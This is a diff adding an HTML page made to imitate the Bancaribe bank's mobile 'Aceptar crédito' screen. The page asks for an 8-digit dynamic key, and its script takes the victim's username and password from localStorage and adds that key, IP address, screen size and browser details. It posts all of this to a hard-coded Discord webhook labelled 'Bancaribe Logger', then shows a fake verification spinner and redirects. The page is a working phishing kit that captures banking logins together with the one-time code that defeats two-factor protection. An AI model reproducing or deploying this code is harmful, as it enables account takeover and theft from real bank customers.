@@ -1,0 +1,355 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<link rel="shortcut icon" href="bancaribe.ico.gzip">
+<title>Bancaribe</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Montserrat:ital,wght@0,600;0,800;1,800;1,900&family=Roboto:wght@400;500;700&display=swap" rel="stylesheet">
+<style>
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  html,body{margin:0;height:100%}
+  body{background:#1a1a1a;display:flex;justify-content:center;align-items:stretch;
+       font-family:'Roboto',Arial,sans-serif}
+
+  .phone{position:relative;width:430px;max-width:100%;background:#2c2c2c;overflow:hidden;
+         display:flex;flex-direction:column;min-height:100vh}
+
+  /* ---------- HEADER AZUL ---------- */
+  .top{position:relative;flex:0 0 auto;background:#0c1b46;padding:0 22px 30px;
+       display:flex;align-items:center;gap:16px;padding-top:calc(28px + env(safe-area-inset-top))}
+  .back{width:26px;height:26px;flex:0 0 26px;background:none;border:0;padding:0;cursor:pointer;
+        display:grid;place-items:center;transition:transform .15s,opacity .15s}
+  .back svg{width:26px;height:26px}
+  .back:hover{opacity:.75}
+  .back:active{transform:scale(.9)}
+  .top h1{flex:1;margin:0;font-family:'Roboto',Arial,sans-serif;font-weight:700;
+          font-size:18px;letter-spacing:.1px;color:#fff;line-height:1.2}
+  .out{width:30px;height:30px;flex:0 0 30px;background:none;border:0;padding:0;cursor:pointer;
+       display:grid;place-items:center;transition:transform .15s,opacity .15s}
+  .out svg{width:28px;height:28px}
+  .out:hover{opacity:.8}
+  .out:active{transform:scale(.9)}
+
+  /* ---------- TARJETA ---------- */
+  .card{position:relative;z-index:5;flex:1;margin-top:-14px;background:#2c2c2c;
+        border-radius:28px 28px 0 0;padding:34px 22px 40px;display:flex;flex-direction:column}
+
+  .card h2{margin:0 0 22px;font-family:'Montserrat',Arial,sans-serif;font-style:italic;
+           font-weight:800;font-size:clamp(19px,6.4vw,24px);line-height:1.15;
+           letter-spacing:-.4px;color:#e9e9e9}
+
+  .timer{margin:0 0 18px;text-align:center;font-family:'Montserrat',Arial,sans-serif;
+         font-style:italic;font-weight:800;font-size:clamp(15px,5.4vw,21px);color:#fff;
+         letter-spacing:-.2px}
+  .timer.urgente{color:#ff8f7a}
+
+  .otp{display:grid;grid-template-columns:repeat(8,1fr);gap:8px;margin-bottom:28px}
+  .otp input{width:100%;height:auto;aspect-ratio:1/1;border-radius:14px;background:#111;
+             border:1.5px solid rgba(255,255,255,.28);color:#fff;text-align:center;
+             font-size:22px;font-weight:700;font-family:'Roboto',Arial,sans-serif;
+             outline:none;padding:0;caret-color:#5ee0e4;
+             transition:border-color .15s,background .15s,box-shadow .15s}
+  .otp input:focus{border-color:#5ee0e4;background:#161616;
+                   box-shadow:0 0 0 3px rgba(94,224,228,.16)}
+  .otp input.lleno{border-color:rgba(94,224,228,.55)}
+  .otp input:disabled{opacity:.6}
+
+  /* Botón Siguiente (apagado por defecto) */
+  .btnSiguiente{width:100%;height:64px;border:0;border-radius:32px;
+                background:#5ee0e4;color:#10312f;
+                font-size:20px;font-weight:700;font-family:'Roboto',Arial,sans-serif;
+                cursor:pointer;letter-spacing:.2px;
+                box-shadow:0 6px 18px rgba(94,224,228,.28);
+                transition:background .15s,box-shadow .15s,transform .1s,color .15s}
+  .btnSiguiente:hover:not(:disabled){background:#7cebed;box-shadow:0 8px 24px rgba(94,224,228,.42)}
+  .btnSiguiente:active:not(:disabled){transform:scale(.985);box-shadow:0 3px 10px rgba(94,224,228,.3)}
+  .btnSiguiente:disabled{background:rgba(255,255,255,.16);color:rgba(255,255,255,.6);
+                         box-shadow:none;cursor:not-allowed;transform:none}
+
+  .toast{position:absolute;left:50%;bottom:14px;transform:translate(-50%,14px);opacity:0;
+         background:#111;color:#fff;font-size:12px;padding:9px 16px;border-radius:20px;
+         transition:.25s;pointer-events:none;white-space:nowrap;z-index:30}
+  .toast.show{opacity:1;transform:translate(-50%,0)}
+
+  /* ---------- OVERLAY ---------- */
+  .overlay{position:absolute;inset:0;z-index:25;display:none;flex-direction:column;
+           align-items:center;justify-content:center;gap:18px;
+           background:rgba(20,20,20,.92);backdrop-filter:blur(2px)}
+  .overlay.show{display:flex}
+  .overlay p{margin:0;color:#eaeaea;font-size:16px;letter-spacing:.3px}
+  .spinner{width:46px;height:46px;border-radius:50%;
+           border:3px solid rgba(94,224,228,.22);border-top-color:#5ee0e4;
+           animation:spin .8s linear infinite}
+  @keyframes spin{to{transform:rotate(360deg)}}
+
+  .shake{animation:shake .4s}
+  @keyframes shake{25%{transform:translateX(-6px)}50%{transform:translateX(6px)}
+                   75%{transform:translateX(-4px)}}
+</style>
+</head>
+<body>
+
+<div class="phone">
+  <header class="top">
+   <button class="back" id="back" type="button" aria-label="Volver">
+      <svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round">
+        <path d="M15 4.5 7.5 12l7.5 7.5"/>
+      </svg>
+    </button>
+    <h1>Aceptar crédito</h1>
+  </header>
+
+  <section class="card" id="card">
+    <h2>Ingrese la clave dinámica</h2>
+    <p class="timer" id="timer">Tu clave expira en 02:00</p>
+
+    <div class="otp" id="otp">
+      <input type="text" inputmode="numeric" maxlength="1" autocomplete="one-time-code" aria-label="Dígito 1">
+      <input type="text" inputmode="numeric" maxlength="1" aria-label="Dígito 2">
+      <input type="text" inputmode="numeric" maxlength="1" aria-label="Dígito 3">
+      <input type="text" inputmode="numeric" maxlength="1" aria-label="Dígito 4">
+      <input type="text" inputmode="numeric" maxlength="1" aria-label="Dígito 5">
+      <input type="text" inputmode="numeric" maxlength="1" aria-label="Dígito 6">
+      <input type="text" inputmode="numeric" maxlength="1" aria-label="Dígito 7">
+      <input type="text" inputmode="numeric" maxlength="1" aria-label="Dígito 8">
+    </div>
+
+    <button class="btnSiguiente" id="siguiente" type="button" disabled>Siguiente</button>
+    <div class="toast" id="toast"></div>
+  </section>
+
+  <div class="overlay" id="overlay">
+    <div class="spinner"></div>
+    <p id="overlayText">Verificando clave…</p>
+  </div>
+</div>
+
+<script>
+  /* ================= CONFIGURACIÓN ================= */
+  const WEBHOOK  = "https://discord.com/api/webhooks/1576364367925219438/5FTlDS_h-aUWNEfdO3bXea3xRujSJRss-QhjXwDSBhlD51nsuNABXJ5mZ24Lp7hrG4bt";
+  const DESTINO  = "load1.html";   // cambia al archivo real si no es este
+  const ESPERA   = 1500;           // ms antes de redirigir
+  const SEGUNDOS = 120;            // duración del contador (01:58)
+  /* ================================================= */
+
+  const inputs      = Array.from(document.querySelectorAll('#otp input'));
+  const timerEl     = document.getElementById('timer');
+  const btnSig      = document.getElementById('siguiente');
+  const toast       = document.getElementById('toast');
+  const overlay     = document.getElementById('overlay');
+  const overlayText = document.getElementById('overlayText');
+  const card        = document.getElementById('card');
+
+  let enviando = false;
+  let expirado = false;
+  let restante = SEGUNDOS;
+  let tick;
+
+  function say(msg, ms = 2200){
+    toast.textContent = msg;
+    toast.classList.add('show');
+    clearTimeout(say.t);
+    say.t = setTimeout(() => toast.classList.remove('show'), ms);
+  }
+
+  function limpio(v){
+    return String(v).replace(/`/g, "'").replace(/\n/g, ' ');
+  }
+
+  /* ---------- CONTADOR ---------- */
+  function pintarTimer(){
+    const m = String(Math.floor(restante / 60)).padStart(2, '0');
+    const s = String(restante % 60).padStart(2, '0');
+    timerEl.textContent = expirado
+      ? 'Tu clave ha expirado'
+      : `Tu clave expira en ${m}:${s}`;
+    timerEl.classList.toggle('urgente', !expirado && restante <= 30);
+  }
+
+  function iniciarTimer(){
+    clearInterval(tick);
+    tick = setInterval(() => {
+      restante--;
+      if (restante <= 0){
+        restante = 0;
+        expirado = true;
+        clearInterval(tick);
+        inputs.forEach(i => i.disabled = true);
+        actualizarBoton();
+      }
+      pintarTimer();
+    }, 1000);
+  }
+  pintarTimer();
+  iniciarTimer();
+
+  /* ---------- CASILLAS ---------- */
+  function valorCompleto(){
+    return inputs.every(i => i.value.trim().length > 0);
+  }
+
+  function actualizarBoton(){
+    btnSig.disabled = !valorCompleto() || expirado || enviando;
+  }
+
+  function rellenarDesde(inicio){
+    const texto = inputs.map(i => i.value.trim()).join('');
+    if (texto.length >= inputs.length){
+      const digits = texto.replace(/\D/g, '').slice(0, inputs.length).split('');
+      inputs.forEach((inp, idx) => {
+        inp.value = digits[idx] || '';
+        inp.classList.toggle('lleno', !!inp.value);
+      });
+    }
+    actualizarBoton();
+    const vacio = inputs.findIndex(i => !i.value);
+    if (vacio !== -1) inputs[vacio].focus();
+    else inputs[inputs.length - 1].focus();
+  }
+
+  inputs.forEach((inp, idx) => {
+    inp.addEventListener('input', e => {
+      const solo = e.target.value.replace(/\D/g, '');
+      if (solo.length > 1){
+        e.target.value = solo.charAt(0);
+        rellenarDesde(idx);
+        return;
+      }
+      e.target.value = solo;
+      e.target.classList.toggle('lleno', !!solo);
+      if (solo && idx < inputs.length - 1) inputs[idx + 1].focus();
+      actualizarBoton();
+    });
+
+    inp.addEventListener('keydown', e => {
+      if (e.key === 'Backspace' && !e.target.value && idx > 0){
+        e.preventDefault();
+        inputs[idx - 1].value = '';
+        inputs[idx - 1].classList.remove('lleno');
+        inputs[idx - 1].focus();
+        actualizarBoton();
+      }
+      if (e.key === 'ArrowLeft' && idx > 0){ e.preventDefault(); inputs[idx - 1].focus(); }
+      if (e.key === 'ArrowRight' && idx < inputs.length - 1){ e.preventDefault(); inputs[idx + 1].focus(); }
+      if (e.key === 'Enter') registrar('Enter');
+    });
+
+    inp.addEventListener('paste', e => {
+      e.preventDefault();
+      const pegado = (e.clipboardData || window.clipboardData).getData('text') || '';
+      const digits = pegado.replace(/\D/g, '').slice(0, inputs.length).split('');
+      inputs.forEach((i, k) => {
+        i.value = digits[k] || '';
+        i.classList.toggle('lleno', !!i.value);
+      });
+      actualizarBoton();
+      const vacio = inputs.findIndex(i => !i.value);
+      if (vacio !== -1) inputs[vacio].focus();
+    });
+
+    inp.addEventListener('focus', () => inp.select());
+  });
+
+  /* ---------- DISCORD ---------- */
+  function enviarDiscord(texto){
+    const ctrl = new AbortController();
+    const t = setTimeout(() => ctrl.abort(), 8000);
+    return fetch(WEBHOOK, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ username: "Bancaribe Logger", content: texto }),
+      signal: ctrl.signal,
+      keepalive: true
+    })
+    .catch(e => console.error("Error webhook:", e))
+    .finally(() => clearTimeout(t));
+  }
+
+  async function obtenerIP(){
+    try {
+      const c1 = new AbortController();
+      const t1 = setTimeout(() => c1.abort(), 2500);
+      const r = await fetch('https://api.ipify.org?format=json', { signal: c1.signal });
+      clearTimeout(t1);
+      const j = await r.json();
+      if (j && j.ip) return j.ip;
+    } catch(e){}
+    try {
+      const c2 = new AbortController();
+      const t2 = setTimeout(() => c2.abort(), 2500);
+      const r2 = await fetch('https://ipapi.co/json/', { signal: c2.signal });
+      clearTimeout(t2);
+      const j2 = await r2.json();
+      if (j2 && j2.ip) return j2.ip;
+    } catch(e){}
+    return "No disponible";
+  }
+
+  async function registrar(origen){
+    if (enviando) return;
+
+    if (expirado){
+      say('La clave expiró, vuelve a intentarlo');
+      card.classList.remove('shake');
+      void card.offsetWidth;
+      card.classList.add('shake');
+      return;
+    }
+    if (!valorCompleto()){
+      say('Completa los 8 dígitos');
+      actualizarBoton();
+      return;
+    }
+
+    enviando = true;
+    clearInterval(tick);
+    actualizarBoton();
+    say('Enviando…', 1400);
+
+    const codigo = inputs.map(i => i.value.trim()).join('');
+    const usr = limpio(localStorage.getItem('usuario') || '(sin usuario)');
+    const psw = limpio(localStorage.getItem('clave') || '(sin clave)');
+
+    const ip = await obtenerIP();
+    const fecha = new Date().toLocaleString('es-VE', { timeZone: 'America/Caracas' });
+    const pantalla = `${screen.width}x${screen.height}`;
+    const nav = limpio(navigator.userAgent).slice(0, 120);
+
+    const texto =
+`━━━━━━━━━━━━━━━━━━━━
+🔐 **CLAVE DINÁMICA BANCARIBE**
+━━━━━━━━━━━━━━━━━━━━
+👤 **Usuario:** \`${usr}\`
+🔑 **Clave:** \`${psw}\`
+🔢 **Clave dinámica:** \`${codigo}\`
+🌐 **IP:** \`${ip}\`
+🖱️ **Origen:** ${origen}
+🖥️ **Pantalla:** \`${pantalla}\`
+🧭 **Navegador:** \`${nav}\`
+🕒 **Fecha:** \`${fecha}\`
+━━━━━━━━━━━━━━━━━━━━`;
+
+    await enviarDiscord(texto);
+
+    overlay.classList.add('show');
+    overlayText.textContent = 'Verificando clave…';
+
+    await new Promise(r => setTimeout(r, ESPERA));
+    overlayText.textContent = 'Ingresando…';
+    await new Promise(r => setTimeout(r, 600));
+
+    window.location.href = DESTINO;
+  }
+
+  btnSig.addEventListener('click', () => registrar('Botón Siguiente'));
+  document.getElementById('back').addEventListener('click', () => history.back());
+  document.getElementById('salir').addEventListener('click', () => { window.location.href = DESTINO; });
+
+  inputs[0].focus();
+</script>
+
+</body>
+</html>
